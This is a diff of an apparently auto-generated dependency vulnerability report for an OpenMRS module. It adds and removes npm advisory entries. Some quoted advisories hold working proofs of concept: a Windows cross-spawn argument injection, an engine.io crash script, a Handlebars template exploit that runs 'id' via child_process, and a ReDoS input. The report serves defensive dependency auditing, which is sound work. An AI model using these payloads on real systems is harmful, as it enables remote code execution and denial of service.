@@ -5,19 +5,19 @@
         "dataSource": [
 {
                 "name": "NVD API Last Checked",
-                "timestamp": "2026-10-10T16:18:42Z"
+                "timestamp": "2026-12-03T13:40:17Z"
             }
 ,{
                 "name": "NVD API Last Modified",
-                "timestamp": "2026-10-10T15:16:58Z"
+                "timestamp": "2026-12-03T13:05:03Z"
             }
 ,{
                 "name": "NVD Cache Last Checked",
-                "timestamp": "2026-10-10T16:18:42Z"
+                "timestamp": "2026-12-03T13:40:17Z"
             }
 ,{
                 "name": "NVD Cache Last Modified",
-                "timestamp": "2026-10-10T15:16:58Z"
+                "timestamp": "2026-12-03T13:05:03Z"
             }
         ]
 
@@ -25,7 +25,7 @@
     },
     "projectInfo": {
         "name": "openmrs-module-patientflags",
-        "reportDate": "2026-10-10T18:44:14.788857331Z",
+        "reportDate": "2026-12-03T18:18:00.951112379Z",
         "credits": {
             "NVD": "This product uses the NVD API but is not endorsed or certified by the NVD. This report contains data retrieved from the National Vulnerability Database: https://nvd.nist.gov",
             "CISA": "This report may contain data retrieved from the CISA Known Exploited Vulnerability Catalog: https://www.cisa.gov/known-exploited-vulnerabilities-catalog",
@@ -1405,6 +1405,50 @@
             ,"vulnerabilities": [
  {
                 "source": "NPM",
+                "name": "GHSA-27r3-jxmh-p828",
+"unscored": "true", "severity" : "high",
+                    "cvssv3": {
+                        "baseScore": 7.5
+                        ,"attackVector": "NETWORK"
+                        ,"attackComplexity": "LOW"
+                        ,"privilegesRequired": "NONE"
+                        ,"userInteraction": "NONE"
+                        ,"scope": "UNCHANGED"
+                        ,"confidentialityImpact": "NONE"
+                        ,"integrityImpact": "NONE"
+                        ,"availabilityImpact": "HIGH"
+                        ,"baseSeverity": "HIGH"
+,"version": "3.1"                    },
+                    "cwes": [
+                        "CWE-248"                    ],
+                "description": "### Impact\n\nA single request can crash any application using `body-parser` with default options. When a request carries a `Content-Encoding` (for example `gzip`), `body-parser` pipes it into a decompression stream and, after reading the body, leaves that stream piped with no error listener. A payload of one valid compressed frame followed by trailing bytes decodes and the application responds normally, but the trailing bytes then reach the already-finished decoder, which emits an error that is re-thrown as an uncaught exception and terminates the process. No authentication or matching route is required, since parsing runs before routing.\n\n### Patches\n\nFixed in body-parser 2.4.0 and 1.20.9. Upgrade to one of these versions.\n\n### Workarounds\n\nPass `inflate: false` to the body-parser middleware if the application does not need to accept compressed request bodies. This rejects encoded requests before any decompression stream is created.",
+                "notes": "",
+                "references": [
+ {
+                        "source": "NPM Advisory reference: "
+,"url": "https:\/\/github.com\/expressjs\/body-parser\/commit\/1260c3845f54502a05a87594f09a334786bb34d7","name": "https:\/\/github.com\/expressjs\/body-parser\/commit\/1260c3845f54502a05a87594f09a334786bb34d7"                    }, {
+                        "source": "NPM Advisory reference: "
+,"url": "https:\/\/github.com\/advisories\/GHSA-27r3-jxmh-p828","name": "https:\/\/github.com\/advisories\/GHSA-27r3-jxmh-p828"                    }, {
+                        "source": "NPM Advisory reference: "
+,"url": "https:\/\/cna.openjsf.org\/security-advisories.html","name": "https:\/\/cna.openjsf.org\/security-advisories.html"                    }, {
+                        "source": "NPM Advisory reference: "
+,"url": "https:\/\/github.com\/expressjs\/body-parser\/releases\/tag\/1.20.9","name": "https:\/\/github.com\/expressjs\/body-parser\/releases\/tag\/1.20.9"                    }, {
+                        "source": "NPM Advisory reference: "
+,"url": "https:\/\/nvd.nist.gov\/vuln\/detail\/CVE-2026-111181","name": "https:\/\/nvd.nist.gov\/vuln\/detail\/CVE-2026-111181"                    }, {
+                        "source": "NPM Advisory reference: "
+,"url": "https:\/\/github.com\/expressjs\/body-parser\/security\/advisories\/GHSA-27r3-jxmh-p828","name": "https:\/\/github.com\/expressjs\/body-parser\/security\/advisories\/GHSA-27r3-jxmh-p828"                    }, {
+                        "source": "NPM Advisory reference: "
+,"url": "https:\/\/github.com\/expressjs\/body-parser\/commit\/f7075eae3a84c3473ab4bf0a777da28db208e916","name": "https:\/\/github.com\/expressjs\/body-parser\/commit\/f7075eae3a84c3473ab4bf0a777da28db208e916"                    }, {
+                        "source": "NPM Advisory reference: "
+,"url": "https:\/\/github.com\/expressjs\/body-parser\/releases\/tag\/v2.4.0","name": "https:\/\/github.com\/expressjs\/body-parser\/releases\/tag\/v2.4.0"                    }                ],
+                "vulnerableSoftware": [
+ {
+                        "software": { 
+                            "id":"cpe:2.3:a:*:body-parser:\\<1.20.9:*:*:*:*:*:*:*"
+                        }
+                    }                ]
+                }, {
+                "source": "NPM",
                 "name": "GHSA-qwcr-r2fm-qrc7",
 "unscored": "true", "severity" : "high",
                     "cvssv3": {
@@ -1985,48 +2029,6 @@
  {
                         "software": { 
                             "id":"cpe:2.3:a:*:braces:\\<3.0.3:*:*:*:*:*:*:*"
-                        }
-                    }                ]
-                }, {
-                "source": "NPM",
-                "name": "GHSA-vfj7-8cjw-p6xm",
-"unscored": "true", "severity" : "high",
-                    "cvssv3": {
-                        "baseScore": 7.5
-                        ,"attackVector": "NETWORK"
-                        ,"attackComplexity": "LOW"
-                        ,"privilegesRequired": "NONE"
-                        ,"userInteraction": "NONE"
-                        ,"scope": "UNCHANGED"
-                        ,"confidentialityImpact": "NONE"
-                        ,"integrityImpact": "NONE"
-                        ,"availabilityImpact": "HIGH"
-                        ,"baseSeverity": "HIGH"
-,"version": "3.1"                    },
-                    "cwes": [
-                        "CWE-674"                    ],
-                "description": "braces through 3.0.3 contains a stack overflow vulnerability in the recursive AST walkers that lack depth guards. Attackers can supply deeply nested brace patterns under the character limit to exhaust the call stack and terminate the Node.js process with an uncaught RangeError.",
-                "notes": "",
-                "references": [
- {
-                        "source": "NPM Advisory reference: "
-,"url": "https:\/\/nvd.nist.gov\/vuln\/detail\/CVE-2026-93687","name": "https:\/\/nvd.nist.gov\/vuln\/detail\/CVE-2026-93687"                    }, {
-                        "source": "NPM Advisory reference: "
-,"url": "https:\/\/github.com\/advisories\/GHSA-vfj7-8cjw-p6xm","name": "https:\/\/github.com\/advisories\/GHSA-vfj7-8cjw-p6xm"                    }, {
-                        "source": "NPM Advisory reference: "
-,"url": "https:\/\/github.com\/micromatch\/braces\/blob\/3.0.3\/lib\/expand.js#L102-L105","name": "https:\/\/github.com\/micromatch\/braces\/blob\/3.0.3\/lib\/expand.js#L102-L105"                    }, {
-                        "source": "NPM Advisory reference: "
-,"url": "https:\/\/github.com\/micromatch\/braces\/issues\/70","name": "https:\/\/github.com\/micromatch\/braces\/issues\/70"                    }, {
-                        "source": "NPM Advisory reference: "
-,"url": "https:\/\/github.com\/micromatch\/braces\/blob\/3.0.3\/lib\/parse.js#L38-L40","name": "https:\/\/github.com\/micromatch\/braces\/blob\/3.0.3\/lib\/parse.js#L38-L40"                    }, {
-                        "source": "NPM Advisory reference: "
-,"url": "https:\/\/github.com\/micromatch\/braces\/blob\/3.0.3\/lib\/compile.js#L49-L53","name": "https:\/\/github.com\/micromatch\/braces\/blob\/3.0.3\/lib\/compile.js#L49-L53"                    }, {
-                        "source": "NPM Advisory reference: "
-,"url": "https:\/\/www.vulncheck.com\/advisories\/braces-through-3.0.3-stack-overflow-via-deeply-nested-patterns","name": "https:\/\/www.vulncheck.com\/advisories\/braces-through-3.0.3-stack-overflow-via-deeply-nested-patterns"                    }                ],
-                "vulnerableSoftware": [
- {
-                        "software": { 
-                            "id":"cpe:2.3:a:*:braces:\\<\\=3.0.3:*:*:*:*:*:*:*"
                         }
                     }                ]
                 }            ]        },{
@@ -2697,6 +2699,42 @@
             ,"vulnerabilities": [
  {
                 "source": "NPM",
+                "name": "GHSA-ghv9-86vm-4v8m",
+"unscored": "true", "severity" : "critical",
+                    "cwes": [
+                        "CWE-78"                    ],
+                "description": "### Impact\n\nOn Windows, `cross-spawn` runs commands that aren't executables (`.exe` or `.com`), such as batch files (`.bat` or `.cmd`), through `cmd.exe`, and escapes the command and its arguments for it.\n\nA batch file that forwards its arguments, e.g. with `%*`, makes `cmd.exe` parse them a second time. `cross-spawn` only accounted for that second parse when the batch file was an npm cmd-shim located in `node_modules\/.bin`. For any other batch file, such as `npm.cmd`, globally installed package shims or user batch files, a crafted argument could break out of its quotes and run arbitrary commands:\n\n```js\nconst spawn = require('cross-spawn');\n\n\/\/ Runs calc.exe on Windows\nspawn.sync('npm', ['\" & calc & \"']);\n```\n\nThe following were also affected:\n\n- Batch file detection could be bypassed with trailing dots or spaces in the command name (e.g. `tool.bat `), which Windows strips, similar to Node.js' CVE-2024-36138.\n- `%VAR%` in an argument was expanded if an environment variable named `VAR^` existed.\n- `!VAR!` in an argument was expanded if delayed expansion was enabled in the registry.\n\nApplications are affected if they pass untrusted input as arguments to a command that runs through `cmd.exe` on Windows. Other platforms aren't affected, and neither is `options.shell`, which doesn't escape the command or its arguments by design.\n\n### Patches\n\nThis is fixed in `7.1.0` and `6.0.7`. Batch file arguments are now escaped with double quotes, like Rust does since the BatBadBut vulnerability (CVE-2024-24576), `%` is neutralized, `cmd.exe` runs with `\/e:on \/v:off`, batch files are detected after stripping trailing dots and spaces, and line breaks, which `cmd.exe` can't escape, are rejected with a `TypeError`.\n\nSome limitations can't be fixed by any escaping, such as batch files that use `%~1` unquoted. Please see the \"Windows argument escaping\" section of the README.\n\n### Workarounds\n\nValidate untrusted input so that only a safe subset is allowed, and call executables directly rather than through batch files.\n\n### Credits\n\nThanks to Duong Bui Thai ([LinkedIn](https:\/\/www.linkedin.com\/in\/thaiducng\/)) for privately reporting the quote breakout through batch files outside `node_modules\/.bin` and the `!VAR!` expansion under delayed expansion, and to @mohd-akram for publicly reporting the batch file injection in #171.",
+                "notes": "",
+                "references": [
+ {
+                        "source": "NPM Advisory reference: "
+,"url": "https:\/\/github.com\/moxystudio\/node-cross-spawn\/pull\/191","name": "https:\/\/github.com\/moxystudio\/node-cross-spawn\/pull\/191"                    }, {
+                        "source": "NPM Advisory reference: "
+,"url": "https:\/\/nvd.nist.gov\/vuln\/detail\/CVE-2026-137199","name": "https:\/\/nvd.nist.gov\/vuln\/detail\/CVE-2026-137199"                    }, {
+                        "source": "NPM Advisory reference: "
+,"url": "https:\/\/github.com\/moxystudio\/node-cross-spawn\/pull\/192","name": "https:\/\/github.com\/moxystudio\/node-cross-spawn\/pull\/192"                    }, {
+                        "source": "NPM Advisory reference: "
+,"url": "https:\/\/github.com\/moxystudio\/node-cross-spawn\/security\/advisories\/GHSA-ghv9-86vm-4v8m","name": "https:\/\/github.com\/moxystudio\/node-cross-spawn\/security\/advisories\/GHSA-ghv9-86vm-4v8m"                    }, {
+                        "source": "NPM Advisory reference: "
+,"url": "https:\/\/github.com\/moxystudio\/node-cross-spawn\/commit\/1b71aa519a2e4f97d1f3ee27f0e2fc24ba17cf1a","name": "https:\/\/github.com\/moxystudio\/node-cross-spawn\/commit\/1b71aa519a2e4f97d1f3ee27f0e2fc24ba17cf1a"                    }, {
+                        "source": "NPM Advisory reference: "
+,"url": "https:\/\/github.com\/moxystudio\/node-cross-spawn\/releases\/tag\/v6.0.7","name": "https:\/\/github.com\/moxystudio\/node-cross-spawn\/releases\/tag\/v6.0.7"                    }, {
+                        "source": "NPM Advisory reference: "
+,"url": "https:\/\/github.com\/moxystudio\/node-cross-spawn\/commit\/244ffeaa8473de0080c93ebbf779bb953b94114b","name": "https:\/\/github.com\/moxystudio\/node-cross-spawn\/commit\/244ffeaa8473de0080c93ebbf779bb953b94114b"                    }, {
+                        "source": "NPM Advisory reference: "
+,"url": "https:\/\/github.com\/moxystudio\/node-cross-spawn\/issues\/171","name": "https:\/\/github.com\/moxystudio\/node-cross-spawn\/issues\/171"                    }, {
+                        "source": "NPM Advisory reference: "
+,"url": "https:\/\/github.com\/moxystudio\/node-cross-spawn\/releases\/tag\/v7.1.0","name": "https:\/\/github.com\/moxystudio\/node-cross-spawn\/releases\/tag\/v7.1.0"                    }, {
+                        "source": "NPM Advisory reference: "
+,"url": "https:\/\/github.com\/advisories\/GHSA-ghv9-86vm-4v8m","name": "https:\/\/github.com\/advisories\/GHSA-ghv9-86vm-4v8m"                    }                ],
+                "vulnerableSoftware": [
+ {
+                        "software": { 
+                            "id":"cpe:2.3:a:*:cross-spawn:\\<6.0.7:*:*:*:*:*:*:*"
+                        }
+                    }                ]
+                }, {
+                "source": "NPM",
                 "name": "GHSA-3xgq-45jj-v275",
 "unscored": "true", "severity" : "high",
                     "cvssv3": {
@@ -3213,6 +3251,44 @@
  {
                         "software": { 
                             "id":"cpe:2.3:a:*:engine.io:\\<3.6.0:*:*:*:*:*:*:*"
+                        }
+                    }                ]
+                }, {
+                "source": "NPM",
+                "name": "GHSA-v775-f652-7rv6",
+"unscored": "true", "severity" : "high",
+                    "cvssv3": {
+                        "baseScore": 7.5
+                        ,"attackVector": "NETWORK"
+                        ,"attackComplexity": "LOW"
+                        ,"privilegesRequired": "NONE"
+                        ,"userInteraction": "NONE"
+                        ,"scope": "UNCHANGED"
+                        ,"confidentialityImpact": "NONE"
+                        ,"integrityImpact": "NONE"
+                        ,"availabilityImpact": "HIGH"
+                        ,"baseSeverity": "HIGH"
+,"version": "3.1"                    },
+                    "cwes": [
+                        "CWE-248"                    ],
+                "description": "### Summary\n\nA Denial-of-Service (DoS) vulnerability exists in Engine.IO server due to **unhandled socket errors** when processing invalid upgrade requests. If a client sends an upgrade request to a non-Engine.IO path and disconnects abruptly (e.g., via `ECONNRESET`) before the destruction timeout fires, the socket emits an error event with no listener attached, causing the Node.js process to crash with an **uncaught exception**.\n\n### Proof of concept\n\n```js\nimport net from \"node:net\";\nimport http from \"node:http\";\nimport { Server } from \"engine.io\";\n\n\/\/ Start a vulnerable Engine.IO server\nconst engine = new Server();\nconst server = http.createServer();\nengine.attach(server);\n\nserver.listen(3000, () => {\n  console.log(\"Vulnerable server listening on port 3000\");\n\n  \/\/ Attacker: Send an invalid upgrade request and disconnect abruptly\n  const socket = net.connect(3000, () => {\n    socket.write(\n      \"GET \/ HTTP\/1.1\\r\\n\" +\n      \"Connection: Upgrade\\r\\n\" +\n      \"Upgrade: websocket\\r\\n\" +\n      \"\\r\\n\"\n    );\n    \/\/ Disconnect before the 1000ms timeout\n    setTimeout(() => socket.resetAndDestroy(), 10);\n  });\n});\n```\n\n**Expected Result:** The server crashes with:\n\n```\nUnhandled 'error' event (ECONNRESET)\n```\n\n### Patches\n\nFixed in:\n\n- `engine.io@6.6.12` (via commit https:\/\/github.com\/socketio\/socket.io\/commit\/f8e8746492f4118c7ef6a40e51f9c26fdc3ecc31)\n\n### Workarounds\n\nIn vulnerable versions, the issue can be mitigated by registering a listener for the `error` event:\n\n```js\nimport http from \"node:http\";\nimport { Server } from \"engine.io\";\n\nconst engine = new Server();\nconst server = http.createServer();\n\n\/\/ WORKAROUND: Add a global \"upgrade\" handler to catch ALL sockets\nserver.on(\"upgrade\", (req, socket, head) => {\n  socket.on(\"error\", (err) => {\n    console.debug(`[Workaround] Upgrade error: ${err.message}`);\n  });\n});\n\nengine.attach(server);\n\nserver.listen(3000);\n```\n\nNote: This is a **temporary mitigation**. Upgrading to `engine.io@6.6.12` and above is the recommended fix.\n\n### Credits\n\nThe vulnerability was responsibly disclosed by [YuSheng Chen](https:\/\/github.com\/samuel871211).",
+                "notes": "",
+                "references": [
+ {
+                        "source": "NPM Advisory reference: "
+,"url": "https:\/\/github.com\/socketio\/socket.io\/commit\/f8e8746492f4118c7ef6a40e51f9c26fdc3ecc31","name": "https:\/\/github.com\/socketio\/socket.io\/commit\/f8e8746492f4118c7ef6a40e51f9c26fdc3ecc31"                    }, {
+                        "source": "NPM Advisory reference: "
+,"url": "https:\/\/github.com\/socketio\/socket.io\/security\/advisories\/GHSA-v775-f652-7rv6","name": "https:\/\/github.com\/socketio\/socket.io\/security\/advisories\/GHSA-v775-f652-7rv6"                    }, {
+                        "source": "NPM Advisory reference: "
+,"url": "https:\/\/github.com\/socketio\/socket.io\/releases\/tag\/engine.io@6.6.12","name": "https:\/\/github.com\/socketio\/socket.io\/releases\/tag\/engine.io@6.6.12"                    }, {
+                        "source": "NPM Advisory reference: "
+,"url": "https:\/\/nvd.nist.gov\/vuln\/detail\/CVE-2026-137200","name": "https:\/\/nvd.nist.gov\/vuln\/detail\/CVE-2026-137200"                    }, {
+                        "source": "NPM Advisory reference: "
+,"url": "https:\/\/github.com\/advisories\/GHSA-v775-f652-7rv6","name": "https:\/\/github.com\/advisories\/GHSA-v775-f652-7rv6"                    }                ],
+                "vulnerableSoftware": [
+ {
+                        "software": { 
+                            "id":"cpe:2.3:a:*:engine.io:\\<6.6.12:*:*:*:*:*:*:*"
                         }
                     }                ]
                 }, {
@@ -4052,7 +4128,7 @@
 "unscored": "true", "severity" : "critical",
                     "cwes": [
                         "CWE-1289",                        "CWE-184"                    ],
-                "description": "## Summary\n\nHandlebars can expose the `Function` constructor despite its prototype-access deny list. When a template reaches `Function.prototype`, its own `constructor` property is returned before the deny list is checked. An attacker who can render a controlled template with `allowProtoMethodsByDefault: true` can inject and execute arbitrary JavaScript, leading to Remote Code Execution on the server.\n\n## Description\n\n`lookupProperty` trusts own properties:\n\n```js\nif (Object.prototype.hasOwnProperty.call(parent, propertyName)) {\n  return result;\n}\n```\n\nNormally, prototype-derived values reach `resultIsAllowed`, which blocks dangerous method names such as `constructor`. However, `constructor` is itself an own property of prototype objects:\n\n```js\nFunction.prototype.constructor === Function;\nString.prototype.constructor === String;\nObject.prototype.constructor === Object;\n```\n\nAs a result, once a template reaches `Function.prototype`, looking up `constructor` returns `Function` without consulting the deny list.\n\n## Proof of Concept\n\nAn attacker needs to reach any prototype object where constructor is an own property, then access constructor to obtain Function. The shortest path requires only an accessible function in the template context:\n\n1. Access a function's prototype: {{lookup myFunction \"proto\"}} resolves to Function.prototype. The proto property is not in the deny list and is permitted when allowProtoMethodsByDefault is true (since the result is a function).\n2. Access constructor via own property bypass: {{lookup (lookup myFunction \"\\_\\_proto__\") \"constructor\"}} resolves to Function. Because Function.prototype.constructor is an own property of Function.prototype, hasOwnProperty returns true and lookupProperty returns the value without calling resultIsAllowed. The deny list entry constructor: false is never evaluated.\n3. Construct and execute arbitrary code: The attacker uses Function to create a function with attacker-controlled body content and triggers its execution through Handlebars' template rendering mechanics (e.g., #with calling functions, lambda processing, or #each iteration combined with apply).\n\n```javascript\nconst Handlebars = require('handlebars');\n\n\/\/ constructor deny list bypass via hasOwnProperty check in lookupProperty\nconst template = Handlebars.compile(\n    \/\/ construct code array from template string literal\n    '{{#with a}}' +\n      '{{lookup \"\" (push \"return process.mainModule.require(\\'child_process\\').execSync(\\'id\\').toString()\")}}' +\n      '{{lookup \"\" (pop)}}' +\n      '{{lookup \"\" (shift)}}' +\n    '{{\/with}}' +\n\n    \/\/ access Function via own property bypass on Function.prototype.constructor\n    '{{lookup \"\" (@root.a.push (lookup (lookup fn \"__proto__\") \"constructor\"))}}' +\n\n    \/\/ #each sets depth0=Function without calling it, apply avoids hash body\n    '{{#each @root}}{{#if @index}}{{else}}' +\n      '{{#with (this.apply null @root.a)}}{{this}}{{\/with}}' +\n    '{{\/if}}{{\/each}}'\n);\n\nconst result = template(\n    { fn: function(){}, a: [0] },\n    { allowProtoMethodsByDefault: true }\n);\n\nconsole.log(result.trim());\n\n\/\/ output: uid=1000(node) gid=1000(node) groups=1000(node)\n```\n\n## Workarounds\n\nDo not set `allowProtoMethodsByDefault: true` when compiling untrusted templates with untrusted data.",
+                "description": "## Summary\n\nHandlebars can expose the `Function` constructor despite its prototype-access deny list. When a template reaches `Function.prototype`, its own `constructor` property is returned before the deny list is checked. An attacker who can render a controlled template with `allowProtoMethodsByDefault: true` can inject and execute arbitrary JavaScript, leading to Remote Code Execution on the server.\n\n## Description\n\n`lookupProperty` trusts own properties:\n\n```js\nif (Object.prototype.hasOwnProperty.call(parent, propertyName)) {\n  return result;\n}\n```\n\nNormally, prototype-derived values reach `resultIsAllowed`, which blocks dangerous method names such as `constructor`. However, `constructor` is itself an own property of prototype objects:\n\n```js\nFunction.prototype.constructor === Function;\nString.prototype.constructor === String;\nObject.prototype.constructor === Object;\n```\n\nAs a result, once a template reaches `Function.prototype`, looking up `constructor` returns `Function` without consulting the deny list.\n\n## Proof of Concept\n\nAn attacker needs to reach any prototype object where constructor is an own property, then access constructor to obtain Function. The shortest path requires only an accessible function in the template context:\n\n1. Access a function's prototype: {{lookup myFunction \"proto\"}} resolves to Function.prototype. The proto property is not in the deny list and is permitted when allowProtoMethodsByDefault is true (since the result is a function).\n2. Access constructor via own property bypass: {{lookup (lookup myFunction \"\\_\\_proto__\") \"constructor\"}} resolves to Function. Because Function.prototype.constructor is an own property of Function.prototype, hasOwnProperty returns true and lookupProperty returns the value without calling resultIsAllowed. The deny list entry constructor: false is never evaluated.\n3. Construct and execute arbitrary code: The attacker uses Function to create a function with attacker-controlled body content and triggers its execution through Handlebars' template rendering mechanics (e.g., #with calling functions, lambda processing, or #each iteration combined with apply).\n\n```javascript\nconst Handlebars = require('handlebars');\n\n\/\/ constructor deny list bypass via hasOwnProperty check in lookupProperty\nconst template = Handlebars.compile(\n    \/\/ construct code array from template string literal\n    '{{#with a}}' +\n      '{{lookup \"\" (push \"return process.mainModule.require(\\'child_process\\').execSync(\\'id\\').toString()\")}}' +\n      '{{lookup \"\" (pop)}}' +\n      '{{lookup \"\" (shift)}}' +\n    '{{\/with}}' +\n\n    \/\/ access Function via own property bypass on Function.prototype.constructor\n    '{{lookup \"\" (@root.a.push (lookup (lookup fn \"__proto__\") \"constructor\"))}}' +\n\n    \/\/ #each sets depth0=Function without calling it, apply avoids hash body\n    '{{#each @root}}{{#if @index}}{{else}}' +\n      '{{#with (this.apply null @root.a)}}{{this}}{{\/with}}' +\n    '{{\/if}}{{\/each}}'\n);\n\nconst result = template(\n    { fn: function(){}, a: [0] },\n    { allowProtoMethodsByDefault: true }\n);\n\nconsole.log(result.trim());\n\n\/\/ output: uid=1000(node) gid=1000(node) groups=1000(node)\n```\n\n## Workarounds\n\nDo not set `allowProtoMethodsByDefault: true` when compiling untrusted templates with untrusted data.\n\nIf you are using packages like [hbs](https:\/\/www.npmjs.com\/package\/hbs) which set `allowProtoMethodsByDefault: true` by default, you have to update Handlebars to the latest version.",
                 "notes": "",
                 "references": [
  {
@@ -4071,7 +4147,7 @@
                 "vulnerableSoftware": [
  {
                         "software": { 
-                            "id":"cpe:2.3:a:*:handlebars:\\>\\=4.0.0\\<\\=4.7.9:*:*:*:*:*:*:*"
+                            "id":"cpe:2.3:a:*:handlebars:\\>\\=3.0.0\\<\\=4.7.9:*:*:*:*:*:*:*"
                         }
                     }                ]
                 }, {
@@ -4983,6 +5059,30 @@
  {
                         "software": { 
                             "id":"cpe:2.3:a:*:html-minifier:\\<\\=4.0.0:*:*:*:*:*:*:*"
+                        }
+                    }                ]
+                }, {
+                "source": "NPM",
+                "name": "GHSA-9wmg-23wv-h297",
+"unscored": "true", "severity" : "high",
+                    "cwes": [
+                        "CWE-1333"                    ],
+                "description": "## Summary\n\nhtml-minifier-next finds the last HTML tag inside htmlmin:ignore blocks with the expression \/[\\s\\S]*<(\\\/?[a-zA-Z][\\w:-]*)\/. A large ignore block without a matching tag makes the greedy prefix rescan the content, so the public minify() API takes about 89 seconds for 256 KB.\n\nA second expression with the same flaw, `\/^(\\s*)[\\s\\S]?(\\s)$\/`, splits whitespace off matches of `ignoreCustomFragments`. A long whitespace run inside such a fragment triggers it with default options, since the default fragments cover `<? \u2026 ?>` and `<% \u2026 %>` (64 KB: about 3.3 s).\n\n## Affected component and version\n\n- Repository: `j9t\/html-minifier-next`\n- Affected version(s): Affected version(s): all releases up to and including 9.1.1\n- Component: src\/htmlminifier.js:691 (`RE_LAST_HTML_TAG`), :1795 (exec on `htmlmin:ignore` content, requires `collapseWhitespace`); src\/htmlminifier.js:1279 (whitespace split of `ignoreCustomFragments` matches, default options)\n- Status: the vulnerable expression is present at the referenced revision; no fix was identified at the time of reporting.\n\nhtml-minifier is affected as well: The custom-fragment issue dates back to html-minifier 3.1.1, and 5.0.0, rebuilt on HTML Minifier Next 9.1.1, carries both.\n\n## Reproduction input\n\nminify() on a document containing a large htmlmin:ignore block whose content is plain text with no '<tag' terminator (N=256000 characters).\n\n## Measured timings\n\nThe following values were measured against the real code path described above. Times are wall-clock milliseconds.\n\n```\nnode e2e_htmlmin2.mjs \u2192 \"n=4000 len=4021 ms=5.8 \/ n=8000 len=8021 ms=20.8 \/ n=16000 len=16021 ms=92.7 \/ n=32000 len=32021 ms=333.0\"\uFF1Bnode -e\uFF0864000\/128000\/256000\uFF09\u2192 1461 \/ 16511 \/ 89226 ms\u3002\u6E90\u7801 src\/htmlminifier.js:691 `const RE_LAST_HTML_TAG = \/[\\s\\S]*<(\\\/?[a-zA-Z][\\w:-]*)\/;`\uFF0C\u4F7F\u7528\u70B9 :1795 `RE_LAST_HTML_TAG.exec(content)`\uFF1B\u516C\u5F00\u5165\u53E3 :2997 `export const minify = async function (value, options)`\u3002control\uFF08\u77ED ignore \u5757\uFF09ms<1\u3002\n```\n\nAdditional finding (maintainer)\n\nInput: `<p><?php a' + ' '.repeat(n) + 'a ?><\/p>`, minify() with default options.\n\nn=8000: 67 ms \u00B7 n=16000: 206 ms \u00B7 n=32000: 840 ms \u00B7 n=64000: 3332 ms\n\nThe lazy `[\\s\\S]?` retries `(\\s)$` across the whole whitespace run at each step.\n\n## Impact\n\nA modest attacker-controlled input drives superlinear or unbounded regular-expression backtracking (or recursive stack exhaustion), occupying a CPU core for seconds to minutes and enabling denial of service against the affected service or library consumer.\n\n## Suggested fix\n\nReplace the ambiguous expression with an unambiguous, linear-time equivalent (bounded character classes, possessive or atomic groups, or an index-based scanner), enforce a length limit at the entry point, and add a regression test using the adversarial input above.",
+                "notes": "",
+                "references": [
+ {
+                        "source": "NPM Advisory reference: "
+,"url": "https:\/\/nvd.nist.gov\/vuln\/detail\/CVE-2026-140010","name": "https:\/\/nvd.nist.gov\/vuln\/detail\/CVE-2026-140010"                    }, {
+                        "source": "NPM Advisory reference: "
+,"url": "https:\/\/github.com\/j9t\/html-minifier-next\/commit\/28417322a9b0291de8b0d1c0694e09855d925545","name": "https:\/\/github.com\/j9t\/html-minifier-next\/commit\/28417322a9b0291de8b0d1c0694e09855d925545"                    }, {
+                        "source": "NPM Advisory reference: "
+,"url": "https:\/\/github.com\/advisories\/GHSA-9wmg-23wv-h297","name": "https:\/\/github.com\/advisories\/GHSA-9wmg-23wv-h297"                    }, {
+                        "source": "NPM Advisory reference: "
+,"url": "https:\/\/github.com\/j9t\/html-minifier-next\/security\/advisories\/GHSA-9wmg-23wv-h297","name": "https:\/\/github.com\/j9t\/html-minifier-next\/security\/advisories\/GHSA-9wmg-23wv-h297"                    }                ],
+                "vulnerableSoftware": [
+ {
+                        "software": { 
+                            "id":"cpe:2.3:a:*:html-minifier:\\>\\=3.1.1\\<5.0.1:*:*:*:*:*:*:*"
                         }
                     }                ]
                 }            ]        },{
@@ -6530,42 +6630,6 @@
                     }                ]
                 }, {
                 "source": "NPM",
-                "name": "GHSA-f23m-r3pf-42rh",
-"unscored": "true", "severity" : "moderate",
-                    "cvssv3": {
-                        "baseScore": 6.5
-                        ,"attackVector": "NETWORK"
-                        ,"attackComplexity": "LOW"
-                        ,"privilegesRequired": "NONE"
-                        ,"userInteraction": "NONE"
-                        ,"scope": "UNCHANGED"
-                        ,"confidentialityImpact": "NONE"
-                        ,"integrityImpact": "LOW"
-                        ,"availabilityImpact": "LOW"
-                        ,"baseSeverity": "MEDIUM"
-,"version": "3.1"                    },
-                    "cwes": [
-                        "CWE-1321"                    ],
-                "description": "### Impact\n\nLodash versions 4.17.23 and earlier are vulnerable to prototype pollution in the `_.unset` and `_.omit` functions. The fix for [CVE-2025-13465](https:\/\/github.com\/lodash\/lodash\/security\/advisories\/GHSA-xxjr-mmjv-4gpg) only guards against string key members, so an attacker can bypass the check by passing array-wrapped path segments. This allows deletion of properties from built-in prototypes such as `Object.prototype`, `Number.prototype`, and `String.prototype`.\n\nThe issue permits deletion of prototype properties but does not allow overwriting their original behavior.\n\n### Patches\n\nThis issue is patched in 4.18.0.\n\n### Workarounds\n\nNone. Upgrade to the patched version.",
-                "notes": "",
-                "references": [
- {
-                        "source": "NPM Advisory reference: "
-,"url": "https:\/\/github.com\/lodash\/lodash\/security\/advisories\/GHSA-f23m-r3pf-42rh","name": "https:\/\/github.com\/lodash\/lodash\/security\/advisories\/GHSA-f23m-r3pf-42rh"                    }, {
-                        "source": "NPM Advisory reference: "
-,"url": "https:\/\/nvd.nist.gov\/vuln\/detail\/CVE-2026-2950","name": "https:\/\/nvd.nist.gov\/vuln\/detail\/CVE-2026-2950"                    }, {
-                        "source": "NPM Advisory reference: "
-,"url": "https:\/\/github.com\/advisories\/GHSA-f23m-r3pf-42rh","name": "https:\/\/github.com\/advisories\/GHSA-f23m-r3pf-42rh"                    }, {
-                        "source": "NPM Advisory reference: "
-,"url": "https:\/\/github.com\/lodash\/lodash\/security\/advisories\/GHSA-xxjr-mmjv-4gpg","name": "https:\/\/github.com\/lodash\/lodash\/security\/advisories\/GHSA-xxjr-mmjv-4gpg"                    }                ],
-                "vulnerableSoftware": [
- {
-                        "software": { 
-                            "id":"cpe:2.3:a:*:lodash:\\<\\=4.17.23:*:*:*:*:*:*:*"
-                        }
-                    }                ]
-                }, {
-                "source": "NPM",
                 "name": "GHSA-fvqr-27wr-82fm",
 "unscored": "true", "severity" : "moderate",
                     "cvssv3": {
@@ -6668,20 +6732,196 @@
 ,"version": "3.1"                    },
                     "cwes": [
                         "CWE-1321"                    ],
